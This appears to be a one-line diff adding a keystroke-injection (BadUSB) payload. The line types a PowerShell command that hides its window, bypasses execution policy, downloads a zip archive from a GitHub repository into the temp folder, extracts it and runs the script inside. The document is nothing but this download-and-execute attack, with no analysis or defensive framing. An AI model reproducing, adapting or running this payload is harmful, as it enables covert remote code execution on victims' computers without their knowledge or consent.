@@ -1,0 +1,1 @@
+STRING powershell -w h -NoP -NonI -Exec Bypass $U='https://github.com/I-Am-Jakoby/I-Am-Jakoby/raw/main/Assets/js.zip';$Z="$env:TMP"+'\js.zip';$D="$env:TMP"+'\js';iwr -Uri $U -O $Z;Expand-Archive $Z -DestinationPath $D\ -Force;powershell $D\js.ps1
